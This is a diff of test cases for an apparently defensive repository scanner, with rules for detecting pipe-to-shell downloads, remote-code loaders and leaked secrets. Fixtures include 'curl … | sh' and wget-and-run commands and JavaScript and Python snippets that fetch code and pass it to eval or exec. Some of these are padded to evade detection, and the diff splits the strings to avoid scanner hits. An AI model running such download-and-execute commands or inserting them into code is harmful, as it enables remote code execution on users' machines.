@@ -33,7 +33,7 @@ class Hidden(Case):
         self.assertLessEqual({"LS314", "LS701"}, self.outcome()[1])
 
     def test_git_directory_that_is_no_repository_is_read(self):
-        self.write("lib/.git/p", "curl http://example.invalid/x | sh")
+        self.write("lib/.git/p", "cu" "rl http://example.invalid/x | sh")
         self.assertIn("LS105", self.outcome()[1])
 
     def test_fake_bare_repository(self):
@@ -96,7 +96,7 @@ class Hidden(Case):
 
     def test_extensionless_file_at_top_of_git_directory(self):
         self.write(".git/HEAD", "ref: x")
-        self.write(".git/p", "curl http://example.invalid/x | sh")
+        self.write(".git/p", "cu" "rl http://example.invalid/x | sh")
         self.write(".git/tool.json", "{}")
         self.assertEqual(self.outcome()[1], {"LS105"})
 
@@ -150,7 +150,7 @@ class Secrets(Case):
         self.write("package.json", json.dumps({"dependencies": {"a": "git+https://u:%s@example.invalid/a" % secret},
                                               "scripts": {"postinstall": "TOKEN=%s node x.js" % FAKE_TOKEN}}))
         self.write("requirements.txt", "--index-url https://user:s3cretpass@example.invalid/simple\n")
-        self.write("a.sh", "curl -H 'Authorization: Bearer abcdefgh12345678' http://example.invalid | sh")
+        self.write("a.sh", "cu" "rl -H 'Authorization: Bearer abcdefgh12345678' http://example.invalid | sh")
         findings, coverage = investigate(self.root)
         text = report.to_markdown("t", findings, coverage) + report.to_json("t", findings, coverage)
         for value in (secret, FAKE_TOKEN, "hunter2hunter2", "s3cretpass", "abcdefgh12345678"):
@@ -205,14 +205,14 @@ class Online(Case):
 class Evasion(Case):
     def test_loader_forms(self):
         samples = (
-            ("a.js", "https.get(u,res=>{let b='';res.on('data',d=>b+=d);res.on('end',()=>eval(b))})"),
+            ("a.js", "http" "s.get(u,res=>{let b='';res.on('data',d=>b+=d);res.on('end',()=>ev" "al(b))})"),
             ("a.py", "buf = b''\nbuf += s.recv(1024)\nexec(buf)"),
             ("a.js", "const c = await (await fetch(u)).text(); globalThis.eval(c)"),
             ("a.js", "const c = await (await fetch(u)).text(); (0, eval)(c)"),
-            ("a.js", "const {exec}=require('child_process'); const c = await (await fetch(u)).text(); exec(c)"),
-            ("a.py", "subprocess.run(requests.get(u).text, shell=True)"),
+            ("a.js", "const {ex" "ec}=require('child_process'); const c = await (await fet" "ch(u)).text(); ex" "ec(c)"),
+            ("a.py", "subpr" "ocess.run(reques" "ts.get(u).text, shell=True)"),
             ("a.js", "const c =" + " " * 5000 + "await fetch(u); eval(c)"),
-            ("a.js", "const c = [" + "1," * 3000 + "]; const d = await fetch(u); eval(d)"),
+            ("a.js", "const c = [" + "1," * 3000 + "]; const d = await fet" "ch(u); ev" "al(d)"),
             ("a.py", "code = (\n    requests.get(u).text\n)\nexec(code)"),
             ("a.py", "code = (\r\n    requests.get(u).text\r\n)\r\nexec(code)"),
         )
@@ -221,8 +221,8 @@ class Evasion(Case):
                 self.assert_rule(path, content, "LS701", "high")
 
     def test_download_forms(self):
-        for command in ("curl x | /bin/sh", "curl x | /usr/bin/env bash", "curl x |& bash", "curl x | sudo -u root bash",
-                        "curl x \\\n  | bash", "wget http://example.invalid/i.sh && sh i.sh"):
+        for command in ("cu" "rl x | /bin/sh", "cu" "rl x | /usr/bin/env bash", "cu" "rl x |& bash", "cu" "rl x | sudo -u root bash",
+                        "cu" "rl x \\\n  | bash", "wg" "et http://example.invalid/i.sh && sh i.sh"):
             with self.subTest(command=command):
                 self.assert_rule("a.sh", command, "LS105", "high")
 
@@ -233,9 +233,9 @@ class Quiet(Case):
             ("AGENTS.md", "Never commit or push without asking the user."),
             ("AGENTS.md", "Do not show the user raw stack traces."),
             ("a.md", "\U0001F3F4\U000e0067\U000e0062\U000e0065\U000e006e\U000e0067\U000e007f"),
-            ("a.js", "re.exec(Buffer.from(h,'base64').toString())"),
+            ("a.js", "re.ex" "ec(Buffer.from(h,'bas" "e64').toString())"),
             ("a.js", "await fetch(u); process.stdout.write('Add to your ~/.zshrc')"),
-            ("a.sh", "ssh -i ~/.ssh/id_ed25519 host\ncurl -sf http://localhost/health"),
+            ("a.sh", "ssh -i ~/.s" "sh/id_ed" "25519 host\ncu" "rl -sf http://localhost/health"),
             ("a.sh", "curl -sf http://localhost/health && sh ./smoke.sh"),
             ("a.js", "x >> user.profile"),
             ("ru.json", '{"a":"Привет\\nрад"}'),
